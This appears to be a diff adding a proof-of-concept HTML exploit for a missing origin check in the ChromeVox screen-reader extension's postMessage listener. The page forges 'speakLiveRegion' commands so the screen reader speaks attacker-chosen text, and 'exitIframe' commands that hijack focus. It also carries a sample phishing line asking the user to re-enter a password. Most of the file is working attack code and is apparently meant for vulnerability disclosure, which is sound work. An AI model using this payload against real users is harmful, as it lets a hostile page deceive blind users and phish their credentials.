@@ -1,0 +1,260 @@
+<!DOCTYPE html>
+<!--
+  PoC: ChromeVox Screen Reader (kgejglhpjiefppelpmljglcjbhoiplfn) v53.0.2784.15
+  Vulnerability: postMessage command injection — no event.origin check
+
+  ATTACK CHAIN:
+  1. content script registers: window.addEventListener('message', messageListener, true)
+  2. messageListener checks ONLY string prefix 'cvox.INTERFRAME:' — NO event.origin check
+  3. Any page can send forged commands to all registered ChromeVox listeners
+  4. 'speakLiveRegion' listener → new NavDescription({text}) → cvox.ChromeVox.tts.speak()
+  5. Screen reader speaks attacker-chosen text into the user's audio channel
+
+  PREREQUISITE: ChromeVox installed AND enabled (Ctrl+Alt+Z to toggle on ChromeOS)
+  SERVE VIA HTTP: python3 -m http.server 8888 → open http://localhost:8888/poc_chromevox_postmessage.html
+-->
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>ChromeVox postMessage Injection PoC</title>
+  <style>
+    body{font-family:monospace;padding:16px;max-width:860px;background:#1a1a1a;color:#ccc}
+    h2{color:#569cd6}
+    button{padding:8px 16px;cursor:pointer;background:#2d2d2d;color:#fff;border:1px solid #555;font-size:14px;margin:4px}
+    button.big{background:#1a472a;border-color:#4ec94e;font-size:15px;padding:10px 20px}
+    button:hover{filter:brightness(1.3)}
+    #log{margin-top:12px;background:#0d0d0d;border:1px solid #333;padding:10px;height:300px;overflow-y:auto;font-size:12px}
+    .hit{color:#4ec94e;font-weight:bold;font-size:13px}
+    .miss{color:#e06c75}
+    .info{color:#777}
+    .warn{color:#e5c07b}
+    .code{color:#c678dd;font-size:11px}
+    #confirm{display:none;margin-top:16px;padding:14px;border:3px solid #4ec94e;background:#0d1f0d;color:#4ec94e;font-size:15px}
+    #prereq{padding:12px;background:#1f1400;border:1px solid #e5c07b;color:#e5c07b;margin-bottom:16px}
+  </style>
+</head>
+<body>
+
+<h2>ChromeVox — postMessage Command Injection PoC</h2>
+
+<div id="prereq">
+  <strong>Prerequisites:</strong><br>
+  1. ChromeVox extension installed (v53.0.2784.15)<br>
+  2. ChromeVox ENABLED — press <strong>Ctrl+Alt+Z</strong> (ChromeOS) or enable in chrome://accessibility<br>
+  3. Turn up your volume — confirmation is auditory + visual log<br>
+  4. Served via HTTP (not file://)
+</div>
+
+<hr style="border-color:#333">
+
+<!--
+  HOW THIS WORKS:
+  ══════════════════════════════════════════════════════════════════
+  chromeVoxChromePageScript.js line 1325:
+
+    cvox.Interframe.messageListener = function(event) {
+      // NO event.origin check — accepts from ANY origin
+      if (typeof event.data === 'string' &&
+          event.data.indexOf('cvox.INTERFRAME:') == 0) {
+        var suffix = event.data.substr('cvox.INTERFRAME:'.length);
+        var message = cvox.ChromeVoxJSON.parse(suffix);
+        // dispatches to all registered listeners...
+        for (var i=0; listener=cvox.Interframe.listeners[i]; i++) {
+          listener(message);
+        }
+      }
+    };
+    window.addEventListener('message', cvox.Interframe.messageListener, true);
+
+  chromeVoxChromePageScript.js line 1795 — speakLiveRegion listener:
+
+    cvox.Interframe.addListener(function(message) {
+      if (message['command'] != 'speakLiveRegion') { return; }
+      var iframes = document.getElementsByTagName('iframe');
+      for (var i=0, iframe; iframe=iframes[i]; i++) {
+        if (iframe.src == message['src']) {         // ← we control both sides
+          if (!cvox.DomUtil.isVisible(iframe)) { return; }
+          var structs = JSON.parse(message['content']);
+          var descriptions = [];
+          for (var j=0; description=structs[j]; j++) {
+            descriptions.push(new cvox.NavDescription(description)); // text field
+          }
+          new cvox.NavigationSpeaker().speakDescriptionArray(
+              descriptions, message['queueMode'], null);
+          // → cvox.ChromeVox.tts.speak(description.text, ...) → AUDIO OUTPUT
+        }
+      }
+    });
+
+  NavDescription constructor (line 1129):
+    this.text = kwargs.text ? kwargs.text : '';
+
+  NavDescription.speak (line 1133):
+    speakArgs.push([this.text, queueMode, this.personality ? this.personality : {}]);
+    cvox.ChromeVox.tts.speak.apply(cvox.ChromeVox.tts, speakArgs[i]);
+  ══════════════════════════════════════════════════════════════════
+-->
+
+<p>This PoC will:</p>
+<ol>
+  <li>Create a visible <code>about:blank</code> iframe (passes <code>isVisible</code> check)</li>
+  <li>Send forged <code>speakLiveRegion</code> command via <code>window.postMessage</code></li>
+  <li>ChromeVox listener receives it (no origin check)</li>
+  <li>Screen reader speaks attacker-controlled text</li>
+</ol>
+
+<button class="big" onclick="runPoC()">▶ Run PoC — Voice Injection</button>
+<button onclick="runExitIframe()">▶ Test exitIframe (focus hijack)</button>
+<button onclick="runCustom()">▶ Custom text injection</button>
+
+<br><br>
+<label style="color:#ccc">Custom text: <input id="custom-text" type="text" value="Security alert. Your session expired. Please re-enter your password." style="width:500px;background:#2d2d2d;color:#fff;border:1px solid #555;padding:4px;font-family:monospace"></label>
+
+<div id="confirm">
+  ChromeVox spoke injected text in user's audio channel.<br>
+  <span id="spoken-text"></span>
+</div>
+
+<div id="log"></div>
+
+<!-- Visible iframe for speakLiveRegion src-matching -->
+<!-- about:blank: node.src = 'about:blank' (truthy → passes isVisible check) -->
+<iframe id="cvox-target" src="about:blank"
+  style="width:120px;height:40px;border:1px solid #444;margin-top:8px"
+  title="ChromeVox target iframe (required for src-match)"></iframe>
+
+<script>
+// ─── Logger ─────────────────────────────────────────────────────────────────
+var logEl = document.getElementById('log');
+function L(msg, cls) {
+  var d = document.createElement('div');
+  d.className = cls || 'info';
+  d.textContent = '[' + new Date().toISOString().substr(11,8) + '] ' + msg;
+  logEl.appendChild(d);
+  logEl.scrollTop = logEl.scrollHeight;
+}
+
+// ─── Listen for any ChromeVox response messages (bidirectional probe) ────────
+window.addEventListener('message', function(event) {
+  if (typeof event.data === 'string' &&
+      event.data.indexOf('cvox.INTERFRAME:') === 0) {
+    try {
+      var msg = JSON.parse(event.data.substr('cvox.INTERFRAME:'.length));
+      L('ChromeVox sent message back → command: "' + msg.command + '"', 'hit');
+      L('Full response: ' + JSON.stringify(msg).substr(0, 120), 'code');
+    } catch(e) {
+      L('ChromeVox raw message received: ' + event.data.substr(0,80), 'hit');
+    }
+  }
+}, false);
+
+// ─── Core injection function ─────────────────────────────────────────────────
+function injectVoice(text, queueMode) {
+  queueMode = queueMode || 0; // 0 = FLUSH (interrupts current speech)
+
+  var iframe = document.getElementById('cvox-target');
+  var resolvedSrc = iframe.src; // 'about:blank'
+
+  L('iframe.src resolved value: "' + resolvedSrc + '"', 'info');
+  L('iframe dimensions: ' + iframe.offsetWidth + 'x' + iframe.offsetHeight, 'info');
+  L('iframe visible in DOM: ' + (iframe.offsetWidth > 0), 'info');
+
+  // Build speakLiveRegion payload
+  // Matches exactly the structure ChromeVox sends internally (line 1823):
+  //   cvox.Interframe.sendMessageToParentWindow({
+  //     command:'speakLiveRegion',
+  //     content: JSON.stringify(navDescriptions),
+  //     queueMode: assertive ? 0 : 1,
+  //     src: window.location.href
+  //   })
+  var payload = {
+    command: 'speakLiveRegion',
+    src: resolvedSrc,           // must match iframe.src exactly
+    content: JSON.stringify([
+      { text: text }            // NavDescription.text → cvox.ChromeVox.tts.speak()
+    ]),
+    queueMode: queueMode
+  };
+
+  var msg = 'cvox.INTERFRAME:' + JSON.stringify(payload);
+
+  L('Sending forged postMessage:', 'warn');
+  L('  prefix: cvox.INTERFRAME:', 'code');
+  L('  command: speakLiveRegion', 'code');
+  L('  src: "' + resolvedSrc + '"', 'code');
+  L('  text: "' + text.substr(0, 60) + '"', 'code');
+
+  // KEY EXPLOIT: postMessage to own window — no origin check in ChromeVox listener
+  window.postMessage(msg, '*');
+
+  L('postMessage dispatched → ChromeVox listener should process it now', 'warn');
+  L('If ChromeVox is active, you should HEAR: "' + text.substr(0, 60) + '"', 'hit');
+
+  document.getElementById('confirm').style.display = 'block';
+  document.getElementById('spoken-text').textContent =
+    'Injected text: "' + text + '"';
+}
+
+// ─── PoC 1: Voice injection ─────────────────────────────────────────────────
+function runPoC() {
+  L('=== PoC 1: speakLiveRegion Voice Injection ===', 'warn');
+  L('Step 1: iframe#cvox-target already in DOM with src="about:blank"', 'info');
+  L('Step 2: Injecting forged speakLiveRegion command...', 'warn');
+  injectVoice(
+    'ChromeVox security test. Voice injection successful. ' +
+    'This text was spoken by an attacker page without user interaction.'
+  );
+}
+
+// ─── PoC 2: enterIframe / exitIframe — focus hijack ─────────────────────────
+function runExitIframe() {
+  L('=== PoC 2: exitIframe — Navigation State Hijack ===', 'warn');
+  L('Sending exitIframe command → triggers window.focus() + serializer.readFrom()', 'warn');
+
+  // This command:
+  // 1. Calls window.focus() — steals focus from current element
+  // 2. Calls cvox.ChromeVox.serializer.readFrom(message) — injects navigation state
+  // content.min.js:1583-1584:
+  //   cvox.ChromeVox.serializer.readFrom(message);
+  //   window.focus();
+  var payload = {
+    command: 'exitIframe',
+    reversed: false,
+    granularity: 'sentence',
+    sourceId: 0
+  };
+
+  window.postMessage('cvox.INTERFRAME:' + JSON.stringify(payload), '*');
+  L('exitIframe sent → window.focus() should be called by ChromeVox', 'warn');
+  L('If ChromeVox is active: navigation cursor should reset', 'hit');
+}
+
+// ─── PoC 3: Custom text ──────────────────────────────────────────────────────
+function runCustom() {
+  var text = document.getElementById('custom-text').value;
+  if (!text) { L('Enter custom text first', 'miss'); return; }
+  L('=== PoC 3: Custom Voice Injection ===', 'warn');
+  injectVoice(text);
+}
+
+// ─── Startup ─────────────────────────────────────────────────────────────────
+L('PoC ready. Monitoring for ChromeVox response messages...', 'info');
+L('Listener: window.addEventListener("message", ...) — watching cvox.INTERFRAME: prefix', 'info');
+
+// Probe: send SET_ID — ChromeVox will ACK only if running inside an iframe
+// (isIframe = window != window.parent). From top-level: no ACK expected.
+// This probes if the content script message listener is reachable at all.
+setTimeout(function() {
+  L('--- Probe: sending SET_ID to test listener reachability ---', 'warn');
+  window.postMessage('cvox.INTERFRAME:' + JSON.stringify({
+    command: 'cvox.INTERFRAME_SET_ID',
+    id: 9999
+  }), '*');
+  L('SET_ID sent (id=9999). ChromeVox processes it silently on top-level page.', 'info');
+  L('No ACK expected from top-level context (sendMessageToParentWindow returns early).', 'info');
+  L('ACK WOULD be received if this ran inside an iframe — proving bidirectional comms.', 'info');
+}, 300);
+</script>
+
+</body>
+</html>
